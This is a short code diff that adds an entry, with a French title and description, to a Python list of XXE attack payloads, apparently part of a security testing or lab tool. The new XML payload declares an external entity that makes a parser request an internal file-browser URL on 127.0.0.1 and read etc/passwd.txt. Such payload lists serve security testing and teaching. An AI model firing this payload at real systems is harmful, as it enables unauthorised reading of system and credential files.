@@ -21,5 +21,17 @@ XXE_PAYLOADS = [
 <root>
     <test>&xxe;</test>
 </root>"""
-    }
+    },
+    {
+    "title": "📁 Vol d'un fichier interne (File Browser)",
+    "description": "Lit un fichier arbitraire via le File Browser interne (ex: etc/passwd.txt)",
+    "xml": """<?xml version="1.0"?>
+<!DOCTYPE foo [
+<!ENTITY xxe SYSTEM "http://127.0.0.1:5002/file?path=etc/passwd.txt">
+]>
+<root>
+    <file>&xxe;</file>
+</root>"""
+}
+
 ]
